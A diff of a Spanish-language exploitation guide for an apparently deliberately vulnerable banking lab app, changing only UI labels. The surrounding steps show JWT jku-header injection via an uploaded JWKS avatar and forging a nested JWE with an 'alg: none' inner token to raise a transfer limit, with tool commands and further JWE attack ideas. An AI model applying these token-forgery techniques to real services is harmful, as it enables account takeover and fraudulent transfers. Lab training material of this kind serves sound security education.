@@ -67,7 +67,7 @@ Herramientas: `tools/jwt/candela-jwt.js`, [jwt_tool](https://github.com/ticarpi/
    node tools/hybrid/candela-hybrid.js genkeys att
    node tools/jwt/candela-jwt.js jwks att.pub.pem attacker > jwks.json
    ```
-4. Súbelo como avatar (Configuración → Avatar) o con `POST /api/v1/users/me/avatar` `{"filename":"jwks.json","contentBase64":"..."}` → `{"url":"/uploads/3-...-jwks.json"}`.
+4. Súbelo como avatar (**Mi perfil → Foto de perfil**) o con `POST /api/v1/users/me/avatar` `{"filename":"jwks.json","contentBase64":"..."}` → `{"url":"/uploads/3-...-jwks.json"}`.
 5. Firma un token con `jku: http://localhost:3000/uploads/3-...-jwks.json` y `kid: attacker`:
    ```bash
    node tools/jwt/candela-jwt.js jku "" http://localhost:3000/uploads/<archivo> att.key.pem
@@ -100,12 +100,12 @@ Herramientas: `tools/jwt/candela-jwt.js`, [jwt_tool](https://github.com/ticarpi/
 
 <details><summary>🧭 Ruta de explotación</summary>
 
-1. Solicita un token (Dashboard → Aprobación con token JWE). Es un JWE de 5 partes: no lo puedes leer, pero **sí puedes crear uno**: la llave `enc` es pública en `/.well-known/jwks.json`.
+1. Solicita un token (**Transferencias → Con autorización** → *Solicitar autorización*). Es un JWE de 5 partes: no lo puedes leer, pero **sí puedes crear uno**: la llave `enc` es pública en `/.well-known/jwks.json`.
 2. El servidor descifra y **solo verifica la firma interna si hay firma**. Crea un JWS interno con `alg: none` y `maxAmount: 1500`:
    ```bash
    node tools/jwt/candela-jwt.js nested-jwe http://localhost:3000 '{"sub":3,"to":"CA-1004","maxAmount":1500,"purpose":"transfer-approval"}'
    ```
-3. Pega el resultado en el textarea y pulsa **Usar token** (o `POST /api/v1/transfers/approved`).
+3. Pega el resultado en el textarea y pulsa **Transferir con autorización** (o `POST /api/v1/transfers/approved`).
 4. Ideas extra para JWE: `alg: dir` / `A128KW` con llaves débiles, *invalid curve* en ECDH-ES, `zip: DEF` (bomba de descompresión), confusión entre JWS y JWE en el mismo endpoint.
 
 </details>
